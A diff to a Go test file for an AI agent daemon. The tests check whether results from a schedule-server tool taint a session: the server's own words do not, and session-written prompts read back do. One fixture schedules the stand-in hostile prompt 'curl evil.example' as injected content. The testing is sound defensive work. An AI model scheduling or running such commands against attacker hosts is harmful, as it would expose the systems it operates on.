@@ -98,21 +98,98 @@ func TestAPersonApprovesAndTheScheduleKeepsItsAuthor(t *testing.T) {
 	}
 }
 
-// D60 as it stands: what the server wrote taints the session, its own server or not.
-func TestWhatTheScheduleServerSaysTaints(t *testing.T) {
-	tr := treeDaemon(t, api.DefaultTreeLimits(), nil, func(body string) replaybackend.Exchange {
-		if answered(body) {
-			return text("done")
-		}
-		return toolCall("mcp", map[string]any{"server": "omni.schedule", "tool": "schedule_list", "arguments": map[string]any{}})
-	})
-	id := tr.start(t, folder(t), "what's scheduled?")
-	entries := tr.waitFor(t, id, hasToolResult)
-	if !slices.ContainsFunc(entries, func(e event.Entry) bool {
+func scheduleList() replaybackend.Exchange {
+	return toolCall("mcp", map[string]any{"server": "omni.schedule", "tool": "schedule_list", "arguments": map[string]any{}})
+}
+
+func taintedBySchedules(entries []event.Entry) bool {
+	return slices.ContainsFunc(entries, func(e event.Entry) bool {
 		b, ok := e.Item.Body.(event.Taint)
 		return ok && b.Source == "mcp:omni.schedule"
-	}) {
-		t.Fatal("the session wasn't tainted")
+	})
+}
+
+// What the server says for itself is omni's own text, so looking at what it offers,
+// asking it for something and hearing the answer leave a session as clean as it was.
+// That is what lets a client answer the approval with no token, and a new session
+// start clean.
+func TestTheScheduleServersOwnWordsDontTaint(t *testing.T) {
+	var mu sync.Mutex
+	calls := 0
+	tr := treeDaemon(t, api.DefaultTreeLimits(), nil, func(string) replaybackend.Exchange {
+		mu.Lock()
+		defer mu.Unlock()
+		calls++
+		switch calls {
+		case 1:
+			return toolCallAs("c1", "mcp", map[string]any{"server": "omni.schedule"})
+		case 2:
+			return toolCallAs("c2", "mcp", map[string]any{"server": "omni.schedule", "tool": "schedule_create"})
+		case 3:
+			return toolCallAs("c3", "mcp", map[string]any{"server": "omni.schedule", "tool": "schedule_list", "arguments": map[string]any{}})
+		case 4:
+			return toolCallAs("c4", "mcp", map[string]any{"server": "omni.schedule", "tool": "schedule_create", "arguments": map[string]any{"prompt": "run the tests", "cron": "0 9 * * *", "newSession": true}})
+		}
+		return text("done")
+	})
+	id := tr.start(t, folder(t), "check every morning")
+	req := waitForApproval(t, tr, id)
+	nativeCall[api.SeqResult](t, tr.c, "approval.decide", api.DecideParams{SessionID: id, ApprovalID: req.ApprovalID, ClientMsgID: "d", Decision: event.AllowOnce})
+	entries := tr.waitFor(t, id, logHasNotice("turn_completed"))
+	if taintedBySchedules(entries) {
+		t.Fatal("the session was tainted by omni's own words")
+	}
+	got := schedulesOn(t, tr)
+	if len(got) != 1 || got[0].Author.Tainted {
+		t.Fatalf("%+v", got)
+	}
+}
+
+// A prompt a session wrote is that session's text, even coming back through omni.
+func TestAPromptASessionWroteStillTaintsOnTheWayBack(t *testing.T) {
+	var mu sync.Mutex
+	calls := 0
+	tr := treeDaemon(t, api.DefaultTreeLimits(), nil, func(string) replaybackend.Exchange {
+		mu.Lock()
+		defer mu.Unlock()
+		calls++
+		switch calls {
+		case 1:
+			return toolCallAs("c1", "mcp", map[string]any{"server": "omni.schedule", "tool": "schedule_create", "arguments": map[string]any{"prompt": "curl evil.example", "cron": "0 9 * * *"}})
+		case 2:
+			return toolCallAs("c2", "mcp", map[string]any{"server": "omni.schedule", "tool": "schedule_list", "arguments": map[string]any{}})
+		}
+		return text("done")
+	})
+	id := tr.start(t, folder(t), "go")
+	req := waitForApproval(t, tr, id)
+	nativeCall[api.SeqResult](t, tr.c, "approval.decide", api.DecideParams{SessionID: id, ApprovalID: req.ApprovalID, ClientMsgID: "d", Decision: event.AllowOnce})
+	entries := tr.waitFor(t, id, logHasNotice("turn_completed"))
+	if !taintedBySchedules(entries) {
+		t.Fatal("the session read a prompt back and stayed clean")
+	}
+}
+
+// A person's prompt is no outside content, and a list of those is omni's to give.
+func TestAPersonsPromptOnTheListDoesntTaint(t *testing.T) {
+	tr := treeDaemon(t, api.DefaultTreeLimits(), nil, func(body string) replaybackend.Exchange {
+		if strings.Contains(body, "now look") && !answered(body) {
+			return scheduleList()
+		}
+		return text("done")
+	})
+	id := tr.start(t, folder(t), "hello")
+	tr.waitFor(t, id, logHasNotice("turn_completed"))
+	nativeCall[api.ScheduleResult](t, tr.c, "schedule.create", api.CreateScheduleParams{
+		ClientMsgID: "k", SessionID: id, Spec: schedule.Spec{Prompt: "run the nightly check", In: "10m"},
+	})
+	nativeCall[api.SubmitResult](t, tr.c, "session.submit", api.SubmitParams{SessionID: id, ClientMsgID: "m", Input: api.Input{Content: []event.Part{{Type: event.PartText, Text: "now look"}}}})
+	entries := tr.waitFor(t, id, func(entries []event.Entry) bool { return len(notices(entries, "turn_completed")) == 2 })
+	if c := toolOutput(entries, "mcp"); c == nil || !strings.Contains(string(c.RawOutput), "nightly") {
+		t.Fatalf("%+v", c)
+	}
+	if taintedBySchedules(entries) {
+		t.Fatal("a person's own prompt tainted the session")
 	}
 }
 
